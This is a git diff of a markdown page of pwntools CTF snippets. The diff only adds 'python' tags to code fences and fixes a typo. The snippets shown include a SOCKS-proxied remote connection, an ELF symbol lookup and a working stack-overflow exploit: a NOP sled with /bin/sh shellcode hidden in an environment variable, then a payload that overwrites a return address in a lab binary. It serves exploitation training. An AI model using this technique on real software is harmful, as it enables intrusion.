@@ -3,7 +3,7 @@ Code snippets for useful performing useful tasks using the [pwntools CTF framewo
 #### Connect to a remote server through a local SOCKS proxy
 ---
 
-```
+```python
 # Check arg count
 if len(sys.argv) < 4:
     print("Usage: ./%s [local_proxy_port] [target_server] [target_port]" % sys.argv[0])
@@ -24,7 +24,7 @@ target = remote(target_server, target_port)
 #### Inject a NOP sled to shellcode in an environment variable
 ---
 
-```
+```python
 # Configure
 ENV_GUESS_ADDR = 0xff9908a3
 DIST_INPUT_BUF_START_TO_RET_ADDR = 256
@@ -33,7 +33,7 @@ NOP_COUNT = 100000
 # Build
 shellcode = asm(pwnlib.shellcraft.i386.linux.sh())
 target = process("./vuln_binary", env={"nop_to_shellcode": "\x90" * NOP_COUNT + shellcode})
-payload = ("\xFF" * DIST_INPUT_BUF_STjjjART_TO_RET_ADDR) + p32(ENV_GUESS_ADDR)
+payload = ("\xFF" * DIST_INPUT_BUF_START_TO_RET_ADDR) + p32(ENV_GUESS_ADDR)
 
 # Run single attempt (alternative: loop with shell functionality test)
 target.sendline(payload)
@@ -42,7 +42,8 @@ target.interactive()
 
 #### Extract symbol info from an ELF
 ---
-```
+
+```python
 # Read libc offsets
 libc = ELF("libc.so.6")
 puts_offset = libc.symbols['puts']
